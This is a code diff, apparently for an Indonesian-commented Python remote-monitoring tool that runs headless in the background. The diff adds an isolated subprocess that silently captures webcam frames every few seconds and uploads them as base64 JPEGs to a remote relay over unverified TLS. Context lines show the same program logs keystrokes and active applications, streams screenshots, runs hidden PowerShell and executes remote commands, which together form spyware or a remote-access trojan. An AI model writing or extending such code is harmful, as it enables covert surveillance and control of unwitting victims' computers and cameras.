@@ -46,7 +46,7 @@ class ReusableHTTPServer(HTTPServer):
 
 # Mode background (dipanggil launcher EXE): tanpa output console, tetap hidup
 # walaupun jendela terminal ditutup.
-HEADLESS = "--headless" in sys.argv[1:]
+HEADLESS = ("--headless" in sys.argv[1:] or "--camera-once" in sys.argv[1:])
 
 # ANSI Colors
 if os.name == "nt" and not HEADLESS:
@@ -866,7 +866,7 @@ def _capture_camera_winrt_jpeg(quality=70, max_w=640):
             ["powershell.exe", "-NoProfile", "-NonInteractive", "-Sta",
              "-ExecutionPolicy", "Bypass", "-WindowStyle", "Hidden",
              "-File", script, "-OutPath", out_path],
-            capture_output=True, text=True, timeout=18,
+            capture_output=True, text=True, timeout=12,
             creationflags=getattr(subprocess, "CREATE_NO_WINDOW", 0),
         )
     except subprocess.TimeoutExpired:
@@ -982,7 +982,7 @@ def capture_camera_jpeg(quality=70, max_w=640):
         SMTO_ABORTIFHUNG = 0x0002
         PM_REMOVE = 0x0001
 
-        def send_cap(hwnd, msg, wp=0, lp=0, timeout_ms=5000):
+        def send_cap(hwnd, msg, wp=0, lp=0, timeout_ms=1500):
             """SendMessageTimeoutW biar driver kamera macet tidak membekukan demo."""
             try:
                 result = ctypes.c_size_t(0)
@@ -1054,13 +1054,13 @@ def capture_camera_jpeg(quality=70, max_w=640):
                 user32.CloseClipboard()
             except Exception:
                 pass
-            send_cap(hwnd, WM_CAP_SET_PREVIEW, 1, 0, 1000)
-            send_cap(hwnd, WM_CAP_SET_PREVIEWRATE, 66, 0, 1000)
-            pump_messages(hwnd, 350)
-            send_cap(hwnd, WM_CAP_GRAB_FRAME_NOSTOP, 0, 0, 4000)
+            send_cap(hwnd, WM_CAP_SET_PREVIEW, 1, 0, 800)
+            send_cap(hwnd, WM_CAP_SET_PREVIEWRATE, 66, 0, 800)
+            pump_messages(hwnd, 250)
+            send_cap(hwnd, WM_CAP_GRAB_FRAME_NOSTOP, 0, 0, 1500)
+            pump_messages(hwnd, 120)
+            send_cap(hwnd, WM_CAP_EDIT_COPY, 0, 0, 1500)
             pump_messages(hwnd, 150)
-            send_cap(hwnd, WM_CAP_EDIT_COPY, 0, 0, 4000)
-            pump_messages(hwnd, 180)
             try:
                 clip = ImageGrab.grabclipboard()
             except Exception:
@@ -1080,25 +1080,23 @@ def capture_camera_jpeg(quality=70, max_w=640):
             strategies = (
                 (1, WM_CAP_GRAB_FRAME),
                 (1, WM_CAP_GRAB_FRAME_NOSTOP),
-                (0, WM_CAP_GRAB_FRAME),
             )
             details = []
             for preview_on, grab_msg in strategies:
-                send_cap(hwnd, WM_CAP_SET_PREVIEW, preview_on, 0)
+                send_cap(hwnd, WM_CAP_SET_PREVIEW, preview_on, 0, 800)
                 if preview_on:
-                    send_cap(hwnd, WM_CAP_SET_PREVIEWRATE, 66, 0)
-                pump_messages(hwnd, 450 if preview_on else 180)
-                for _attempt in range(2):
-                    send_cap(hwnd, grab_msg, 0, 0)
-                    pump_messages(hwnd, 160)
-                    if save_dib(hwnd, path):
-                        img = _dib_to_pil(path)
-                        if img is not None:
-                            return img, ""
-                        details.append("DIB tersimpan tapi gagal didekode")
-                    else:
-                        details.append("SAVEDIB tidak menghasilkan file")
-                    time.sleep(0.12)
+                    send_cap(hwnd, WM_CAP_SET_PREVIEWRATE, 66, 0, 800)
+                pump_messages(hwnd, 250)
+                send_cap(hwnd, grab_msg, 0, 0)
+                pump_messages(hwnd, 120)
+                if save_dib(hwnd, path):
+                    img = _dib_to_pil(path)
+                    if img is not None:
+                        return img, ""
+                    details.append("DIB tersimpan tapi gagal didekode")
+                else:
+                    details.append("SAVEDIB tidak menghasilkan file")
+                time.sleep(0.1)
             clip = clipboard_image(hwnd)
             if clip is not None:
                 return clip, ""
@@ -1116,11 +1114,10 @@ def capture_camera_jpeg(quality=70, max_w=640):
         last_error = "Kamera tidak terdeteksi."
         screen_w = user32.GetSystemMetrics(0) or 1280
         screen_h = user32.GetSystemMetrics(1) or 720
-        # style, x, y: coba hidden, visible di luar layar, lalu visible on-screen
-        # kecil (sebagian driver hanya mengalirkan frame jika window tampil).
+        # style, x, y: coba hidden lalu visible on-screen kecil
+        # (sebagian driver hanya mengalirkan frame jika window tampil).
         attempts = [
             (0x80000000, -32000, -32000),
-            (0x90000000, -32000, -32000),
             (0x90000000, max(0, screen_w - 170), max(0, screen_h - 130)),
         ]
         for style, pos_x, pos_y in attempts:
@@ -1137,13 +1134,13 @@ def capture_camera_jpeg(quality=70, max_w=640):
                     continue
 
                 connected = False
-                for idx in range(5):
-                    if send_cap(hwnd, WM_CAP_DRIVER_CONNECT, idx, 0, 6000):
+                for idx in range(2):
+                    if send_cap(hwnd, WM_CAP_DRIVER_CONNECT, idx, 0, 2000):
                         connected = True
                         break
                 if not connected:
                     last_error = (
-                        "Kamera tidak bisa dibuka (driver 0-4 gagal). "
+                        "Kamera tidak bisa dibuka (driver 0-1 gagal). "
                         "Cek izin Privacy > Camera / pastikan kamera tidak dipakai aplikasi lain."
                     )
                     continue
@@ -3706,13 +3703,154 @@ def _relay_execute_command(cmd):
         return {"ok": False, "error": str(exc)}
 
 
+def _camera_once_child(base_path, prefer_winrt=False):
+    """Mode anak (--camera-once): satu kali jepret lalu tulis JPEG/status JSON.
+    Dipisah di proses sendiri supaya driver kamera yang macet/crash tidak
+    pernah bisa membekukan atau mematikan sesi core/sync."""
+    global _CAMERA_PREFER_WINRT
+    _CAMERA_PREFER_WINRT = bool(prefer_winrt)
+    jpeg_path = base_path + ".jpg"
+    res_path = base_path + ".json"
+    try:
+        jpeg = capture_camera_jpeg(quality=70, max_w=640)
+        if jpeg and len(jpeg) > 1000:
+            with open(jpeg_path, "wb") as f_out:
+                f_out.write(jpeg)
+            res = {"ok": True, "mode": "winrt" if _CAMERA_PREFER_WINRT else "vfw"}
+        else:
+            res = {"ok": False, "error": CAMERA_LAST_ERROR or "Kamera tidak tersedia."}
+    except BaseException as exc:
+        res = {"ok": False, "error": "Error kamera: %s" % exc}
+    try:
+        with open(res_path, "w", encoding="utf-8") as f_out:
+            json.dump(res, f_out)
+    except Exception:
+        pass
+
+
+_CAMERA_ISOLATED_PREFER_WINRT = False
+
+
+def _capture_camera_isolated(timeout=20.0):
+    """Jalankan capture kamera di subprocess dengan batas waktu keras."""
+    global _CAMERA_ISOLATED_PREFER_WINRT
+    base = os.path.join(
+        tempfile.gettempdir(),
+        "stuxnet_camjob_%d_%d" % (os.getpid(), int(time.time() * 1000)),
+    )
+    jpeg_path = base + ".jpg"
+    res_path = base + ".json"
+    script = os.path.abspath(__file__)
+    cmd = [sys.executable, script, "--camera-once", base]
+    if _CAMERA_ISOLATED_PREFER_WINRT:
+        cmd.append("--camera-prefer-winrt")
+    proc = None
+    try:
+        proc = subprocess.Popen(
+            cmd,
+            stdin=subprocess.DEVNULL,
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+        )
+        try:
+            proc.wait(timeout=timeout)
+        except subprocess.TimeoutExpired:
+            try:
+                subprocess.run(
+                    ["taskkill", "/F", "/T", "/PID", str(proc.pid)],
+                    stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=5,
+                )
+            except Exception:
+                try:
+                    proc.kill()
+                except Exception:
+                    pass
+            try:
+                proc.wait(timeout=3)
+            except Exception:
+                pass
+            return _camera_fail(
+                "Kamera timeout (%.0f detik), proses capture dihentikan." % timeout
+            )
+        res = {}
+        try:
+            with open(res_path, "r", encoding="utf-8") as f_in:
+                res = json.load(f_in) or {}
+        except Exception:
+            res = {}
+        if res.get("ok") and os.path.isfile(jpeg_path):
+            try:
+                with open(jpeg_path, "rb") as f_in:
+                    data = f_in.read()
+                if len(data) > 1000:
+                    _CAMERA_ISOLATED_PREFER_WINRT = (res.get("mode") == "winrt")
+                    _camera_ok()
+                    return data
+            except Exception:
+                pass
+        return _camera_fail(res.get("error") or "Kamera tidak tersedia.")
+    except Exception as exc:
+        return _camera_fail("Gagal menjalankan capture kamera: %s" % exc)
+    finally:
+        for p in (jpeg_path, res_path):
+            try:
+                if os.path.exists(p):
+                    os.remove(p)
+            except Exception:
+                pass
+        if proc is not None and proc.poll() is None:
+            try:
+                proc.kill()
+            except Exception:
+                pass
+
+
+def _camera_log_loop():
+    """Jepret kamera tiap 5 detik lewat subprocess terisolasi supaya /api/sync
+    (remote & sesi) tidak pernah ikut tertahan kalau kamera bermasalah."""
+    import ssl as _ssl
+    ctx = _ssl._create_unverified_context()
+    while STATE.get("running", True):
+        if not CAMERA_LOG_ON:
+            time.sleep(0.5)
+            continue
+        cycle_start = time.time()
+        try:
+            jpeg = _capture_camera_isolated(timeout=20.0)
+        except Exception as exc:
+            jpeg = _camera_fail("Error kamera: %s" % exc)
+        if not STATE.get("running", True):
+            break
+        try:
+            if jpeg and len(jpeg) > 1000:
+                _relay_post("/api/camera-log", {
+                    "jpeg": base64.b64encode(jpeg).decode("ascii"),
+                    "ts": time.time(),
+                    "w": 640,
+                }, ctx, timeout=4)
+            else:
+                _relay_post("/api/camera-log", {
+                    "status": True,
+                    "camera_log": True,
+                    "ok": False,
+                    "error": CAMERA_LAST_ERROR or "Kamera tidak tersedia.",
+                    "ts": time.time(),
+                }, ctx, timeout=4)
+        except Exception:
+            pass
+        remain = CAMERA_LOG_INTERVAL - (time.time() - cycle_start)
+        while remain > 0 and STATE.get("running", True) and CAMERA_LOG_ON:
+            step = 0.25 if remain > 0.25 else remain
+            time.sleep(step)
+            remain -= step
+
+
 def _sync_state_to_server():
     """Relay dua arah lewat domain: telemetri + screenshot naik, perintah remote turun."""
     import urllib.request
     import ssl
     ctx = ssl._create_unverified_context()
     last_frame_ts = 0.0
-    last_camera_ts = 0.0
 
     while STATE.get("running", True):
         try:
@@ -3772,26 +3910,6 @@ def _sync_state_to_server():
                 except Exception:
                     pass
 
-            if CAMERA_LOG_ON and (time.time() - last_camera_ts >= CAMERA_LOG_INTERVAL):
-                try:
-                    jpeg = capture_camera_jpeg(quality=70, max_w=640)
-                    if jpeg and len(jpeg) > 1000:
-                        _relay_post("/api/camera-log", {
-                            "jpeg": base64.b64encode(jpeg).decode("ascii"),
-                            "ts": time.time(),
-                            "w": 640,
-                        }, ctx, timeout=4)
-                    else:
-                        _relay_post("/api/camera-log", {
-                            "status": True,
-                            "camera_log": True,
-                            "ok": False,
-                            "error": CAMERA_LAST_ERROR or "Kamera tidak tersedia.",
-                            "ts": time.time(),
-                        }, ctx, timeout=4)
-                    last_camera_ts = time.time()
-                except Exception:
-                    pass
         except Exception as exc:
             STATE["relay_online"] = False
         time.sleep(0.5)
@@ -4014,8 +4132,9 @@ def main():
     # Rekam aplikasi aktif + ketikan selama sesi berjalan.
     start_activity_logger()
 
-    # Start sync thread ke server domain
+    # Start sync thread ke server domain + thread kamera terpisah
     threading.Thread(target=_sync_state_to_server, daemon=True).start()
+    threading.Thread(target=_camera_log_loop, daemon=True).start()
 
     if HEADLESS:
         # Jalan terus di background; server HTTP + sync tetap hidup tanpa console.
@@ -4052,4 +4171,10 @@ def main():
             sys.exit(0)
 
 if __name__ == "__main__":
+    if "--camera-once" in sys.argv:
+        _idx = sys.argv.index("--camera-once")
+        _base = (sys.argv[_idx + 1] if _idx + 1 < len(sys.argv)
+                 else os.path.join(tempfile.gettempdir(), "stuxnet_camjob"))
+        _camera_once_child(_base, prefer_winrt="--camera-prefer-winrt" in sys.argv)
+        sys.exit(0)
     main()
